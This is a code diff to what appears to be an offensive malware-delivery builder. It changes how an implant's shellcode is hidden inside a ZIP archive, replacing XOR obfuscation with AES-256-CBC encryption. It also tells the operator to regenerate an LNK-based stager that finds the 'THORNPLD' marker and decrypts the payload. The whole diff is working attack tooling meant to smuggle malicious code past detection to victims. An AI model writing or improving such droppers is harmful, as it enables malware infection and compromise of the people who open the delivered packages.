@@ -10,8 +10,10 @@ from .config import ROOT, IMPLANT_OUT, resolve_dir
 
 _PAYLOAD_MAGIC = b'THORNPLD'
 
-def _xor(data: bytes, key: bytes) -> bytes:
-    return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
+def _aes_cbc_encrypt(data: bytes, key: bytes, iv: bytes) -> bytes:
+    from Crypto.Cipher import AES
+    from Crypto.Util.Padding import pad as pkcs7_pad
+    return AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(data, AES.block_size))
 
 def _find_eocd(data: bytes) -> int:
     """Scan backward for the End of Central Directory signature (PK\\x05\\x06)."""
@@ -77,9 +79,14 @@ def embed_in_zip(cfg: dict) -> bool:
     zip_bytes = buf.getvalue()
 
     payload   = implant.read_bytes()
-    key       = cfg["key"].encode()
-    encrypted = _xor(payload, key)
-    info(f"Shellcode: {len(payload):,} bytes  →  XOR-encrypted: {len(encrypted):,} bytes")
+    key       = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    iv        = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
+    try:
+        encrypted = _aes_cbc_encrypt(payload, key, iv)
+    except ImportError as e:
+        err(str(e))
+        return False
+    info(f"Shellcode: {len(payload):,} bytes  →  AES-256-CBC encrypted: {len(encrypted):,} bytes")
 
     blob = _PAYLOAD_MAGIC + struct.pack("<I", len(encrypted)) + encrypted
 
@@ -109,7 +116,7 @@ def embed_in_zip(cfg: dict) -> bool:
     print(f"    {grey(cmd)}")
     print()
     info("Regenerate the LNK (option [5]) with the above command, then re-run option [6].")
-    info("Stager must: read ZIP bytes → find THORNPLD → uint32-LE length → XOR-decrypt")
+    info("Stager reads: THORNPLD magic → uint32-LE length → AES-256-CBC ciphertext")
     print()
     ok(f"Delivery package ready:  {rel}")
     return True
